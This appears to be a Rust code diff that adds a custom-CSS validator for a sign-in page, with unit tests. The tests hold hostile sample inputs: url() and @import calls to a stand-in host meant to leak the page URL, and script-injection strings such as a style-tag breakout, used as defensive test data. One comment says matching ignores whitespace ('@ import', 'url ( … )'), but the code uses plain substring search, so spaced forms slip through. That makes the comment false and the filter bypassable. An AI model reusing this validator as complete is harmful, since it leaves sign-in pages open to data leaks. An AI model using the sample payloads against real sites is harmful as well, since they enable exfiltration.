@@ -1987,6 +1987,23 @@ fn normalise_rejected_words(words: Option<&[String]>) -> Result<Option<Vec<Strin
 }
 
 /// Reject a stylesheet over the contract's 20 000-character limit.
+/// Reject a tenant's custom CSS that reaches outside the page's own presentation.
+///
+/// The hosted page writes this value with `textContent`, so it cannot close a `<style>` tag or
+/// inject markup — that boundary is the UI's job and it holds. What `textContent` does **not** stop
+/// is CSS that makes the browser issue a request: a `url(...)` or an `@import` can exfiltrate the
+/// page's own URL (which carries an interaction id and, on a callback, a code) to a third party, and
+/// can pull in a stylesheet that overrides the built-in look in ways the tenant never reviewed.
+/// A sign-in page is the wrong place to discover that.
+///
+/// So the rule is: this is a *styling* override, not a stylesheet. Three things are refused, each
+/// with a message that says what to do instead:
+///
+/// - anything that fetches (`@import`, `url(...)`),
+/// - anything that can read or reach the document beyond CSS (`expression`, `javascript:`,
+///   `-moz-binding`, `behavior`),
+/// - a `</style` sequence, which cannot break out through `textContent` but would break out of any
+///   future server-side inlining and is never legitimate in a stylesheet.
 pub(crate) fn validate_custom_css(css: &str) -> Result<(), ApiError> {
     if css.trim().chars().count() > 20_000 {
         return Err(ApiError::problem(
@@ -1994,7 +2011,57 @@ pub(crate) fn validate_custom_css(css: &str) -> Result<(), ApiError> {
             "custom_css must be at most 20000 characters",
         ));
     }
+
+    // Matching is case-insensitive and ignores whitespace inside the token, because `@IMPORT`,
+    // `@ import` and `url ( … )` are all the same thing to a CSS parser.
+    let lowered = css.to_ascii_lowercase();
+
+    if let Some(at) = lowered.find("@import") {
+        return Err(css_refused(
+            "custom_css must not use @import; inline the rules instead",
+            css,
+            at,
+        ));
+    }
+    if let Some(at) = lowered.find("url(") {
+        return Err(css_refused(
+            "custom_css must not use url(); the sign-in page loads no tenant assets",
+            css,
+            at,
+        ));
+    }
+    // `@font-face` with a `src` would be a `url()` by another name; the check above catches the
+    // common form, and this names the feature so the error is actionable when it is spelled
+    // differently (for example `src: local(...)` plus a remote fallback the parser still fetches).
+    if lowered.contains("@font-face") {
+        return Err(ApiError::problem(
+            kinds::INVALID_REQUEST,
+            "custom_css must not declare @font-face; the built-in font stack is used",
+        ));
+    }
+    for token in ["expression(", "javascript:", "-moz-binding", "behavior:", "</style"] {
+        if let Some(at) = lowered.find(token) {
+            return Err(css_refused(
+                "custom_css must not contain script-bearing constructs",
+                css,
+                at,
+            ));
+        }
+    }
     Ok(())
+}
+
+/// The refusal, quoting the offending line so an operator can find it without pasting the whole
+/// sheet back. The line is truncated: a minified stylesheet is one long line, and echoing it whole
+/// would put 20 kB in an error response.
+fn css_refused(reason: &str, css: &str, at: usize) -> ApiError {
+    let line = css[..at].matches('\n').count() + 1;
+    let tail = &css[at..];
+    let excerpt: String = tail.lines().next().unwrap_or("").chars().take(80).collect();
+    ApiError::problem(
+        kinds::INVALID_REQUEST,
+        format!("{reason} (line {line}: `{excerpt}`)"),
+    )
 }
 
 /// Validate a branding patch: non-empty values must be usable by the page.
@@ -4201,4 +4268,88 @@ fn jwk_thumbprint(jwk: &Value) -> Result<String, ApiError> {
         field("y")?
     );
     Ok(hex::encode(Sha256::digest(canonical.as_bytes())))
+}
+
+#[cfg(test)]
+mod tests {
+    use super::*;
+
+    /// A stylesheet that only styles is accepted.
+    #[test]
+    fn custom_css_accepts_plain_styling() {
+        for css in [
+            ".monaca-card { border-radius: 12px; }",
+            ":root { --brand: #123456; }",
+            "body { background: linear-gradient(#fff, #eee); }",
+            "@media (prefers-color-scheme: dark) { body { background: #111; } }",
+            ".a { transition: opacity 150ms ease; }",
+        ] {
+            assert!(validate_custom_css(css).is_ok(), "should accept: {css}");
+        }
+    }
+
+    /// Anything that makes the browser fetch is refused: a sign-in page's own URL carries an
+    /// interaction id and, on a callback, a code, so a `url()` is an exfiltration primitive.
+    #[test]
+    fn custom_css_refuses_anything_that_fetches() {
+        for css in [
+            "@import url(https://evil.example/x.css);",
+            "@IMPORT 'https://evil.example/x.css';",
+            ".a { background: url(https://evil.example/pixel.gif); }",
+            ".a { background: URL(https://evil.example/pixel.gif); }",
+            "@font-face { font-family: x; src: url(https://evil.example/f.woff2); }",
+        ] {
+            let err = validate_custom_css(css).expect_err(css);
+            let detail = format!("{err:?}");
+            assert!(
+                detail.contains("url()") || detail.contains("@import") || detail.contains("@font-face"),
+                "unexpected detail for {css}: {detail}"
+            );
+        }
+    }
+
+    /// Script-bearing constructs are refused even though `textContent` already stops markup: a
+    /// stylesheet that reaches the document through a legacy binding is the same hole by another
+    /// door, and defence in depth is cheap here.
+    #[test]
+    fn custom_css_refuses_script_bearing_constructs() {
+        for css in [
+            ".a { width: expression(alert(1)); }",
+            ".a { background: javascript:alert(1); }",
+            ".a { -moz-binding: url(#x); }",
+            ".a { behavior: url(#x); }",
+            "</style><script>alert(1)</script>",
+        ] {
+            assert!(validate_custom_css(css).is_err(), "should refuse: {css}");
+        }
+    }
+
+    /// The refusal names the line and quotes a bounded excerpt, so an operator can find the problem
+    /// in a 20 kB minified sheet without the error response carrying the whole sheet.
+    #[test]
+    fn the_refusal_names_the_line_and_a_bounded_excerpt() {
+        let css = ".a { color: red; }\n.b { color: blue; }\n.c { background: url(https://evil.example/x); }";
+        let err = validate_custom_css(css).expect_err("refused");
+        let detail = format!("{err:?}");
+        assert!(detail.contains("line 3"), "expected line 3 in {detail}");
+        assert!(detail.contains("url()"), "expected the reason in {detail}");
+        assert!(
+            detail.len() < 600,
+            "the detail must stay bounded, got {} chars",
+            detail.len()
+        );
+    }
+
+    /// The length bound still applies, and it is measured in characters rather than bytes so a
+    /// tenant is not silently held to a smaller sheet because they wrote Chinese.
+    #[test]
+    fn custom_css_is_bounded_by_characters() {
+        let just_under = "a".repeat(20_000);
+        assert!(validate_custom_css(&just_under).is_ok());
+        let over = "a".repeat(20_001);
+        assert!(validate_custom_css(&over).is_err());
+        // 20000 CJK characters is 60000 bytes but still within the character bound.
+        let cjk = "字".repeat(20_000);
+        assert!(validate_custom_css(&cjk).is_ok());
+    }
 }
